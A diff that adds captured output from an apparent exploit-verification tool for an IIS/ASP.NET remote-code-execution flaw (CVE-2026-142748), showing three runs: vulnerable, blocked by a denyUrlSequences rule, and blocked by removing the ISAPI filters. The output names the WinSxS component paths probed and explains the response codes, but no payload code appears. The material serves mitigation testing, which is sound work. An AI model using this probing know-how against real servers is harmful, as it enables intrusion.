@@ -1,0 +1,59 @@
+# RUN 1: unmitigated host  (exit code 1)
+NemesIIS exploit verification -- CVE-2026-142748
+*** THIS SENDS THE ACTUAL EXPLOIT. Use only on systems you own. ***
+Target : http://198.51.100.20:80
+Marker : ac97d0ff-b6a0-4f7f-b094-7fad96833c22
+WinSxS : 3 component name(s) to try
+GET /  : HTTP 200  (Server: Microsoft-IIS/10.0)
+
+  x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b
+    -> HTTP 404
+  x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515
+    -> HTTP 200  X-Marker: ac97d0ff-b6a0-4f7f-b094-7fad96833c22
+
+VULNERABLE -- the response carries X-Marker with this run's value: code sent in the URL ran on the server.
+  Marker    : ac97d0ff-b6a0-4f7f-b094-7fad96833c22
+  Component : x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515
+Patch (December 2026 .NET Framework update) and restart the host.
+# RUN 2: denyUrlSequences '...' in place  (exit code 0)
+NemesIIS exploit verification -- CVE-2026-142748
+*** THIS SENDS THE ACTUAL EXPLOIT. Use only on systems you own. ***
+Target : http://198.51.100.20:80
+Marker : 9c1d764e-119a-45d7-b292-6f0713127bd2
+WinSxS : 3 component name(s) to try
+GET /  : HTTP 200  (Server: Microsoft-IIS/10.0)
+
+  x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b
+    -> HTTP 404
+  x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515
+    -> HTTP 404
+  amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f
+    -> HTTP 404
+
+NOT_CONFIRMED -- no X-Marker header came back.
+This does NOT prove the host is patched.
+  HTTP 404: page not found: this WinSxS component is not on the host, or IIS Request Filtering denied the URL (404.5)
+If every answer is 404, get the host's own component name from Get-NemesIISHostState.ps1
+(WinSxS webadmin comps) and pass it with --winsxs-component. The patch state itself is
+the System.Web.dll version that script reports.
+# RUN 3: aspnet_filter.dll ISAPI filters removed, no Request Filtering rules  (exit code 0)
+NemesIIS exploit verification -- CVE-2026-142748
+*** THIS SENDS THE ACTUAL EXPLOIT. Use only on systems you own. ***
+Target : http://198.51.100.20:80
+Marker : 3679ba16-9cff-4006-90a4-6b816a5fb70f
+WinSxS : 3 component name(s) to try
+GET /  : HTTP 200  (Server: Microsoft-IIS/10.0)
+
+  x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b
+    -> HTTP 400
+  x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515
+    -> HTTP 400
+  amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f
+    -> HTTP 400
+
+NOT_CONFIRMED -- no X-Marker header came back.
+This does NOT prove the host is patched.
+  HTTP 400: rejected before the page was compiled: the host is patched, the application targets .NET 4.6.2 or later (legacy path handling off), or the cookieless filter is not active
+If every answer is 404, get the host's own component name from Get-NemesIISHostState.ps1
+(WinSxS webadmin comps) and pass it with --winsxs-component. The patch state itself is
+the System.Web.dll version that script reports.
